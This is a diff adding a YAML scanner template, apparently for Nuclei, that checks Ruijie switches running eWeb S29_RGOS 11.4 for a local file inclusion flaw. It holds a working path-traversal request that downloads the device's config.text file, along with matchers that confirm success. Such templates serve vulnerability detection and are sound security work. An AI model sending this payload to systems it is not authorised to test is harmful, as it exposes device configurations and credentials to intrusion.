@@ -1,0 +1,29 @@
+id: ruijie-networks-lfi
+info:
+  name: Ruijie Networks Switch eWeb S29_RGOS 11.4 - Local File Inclusion
+  severity: high
+  tags:
+  - ruijie
+  - lfi
+  - edb
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/download.do?file=../../../../config.text'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: header
+    condition: or
+    words:
+    - filename="config.text"
+    - 'Content-Type: application/octet-stream'
+  - type: word
+    part: body
+    condition: and
+    words:
+    - version S29_RGOS 11.4
+  - type: status
+    status:
+    - 200
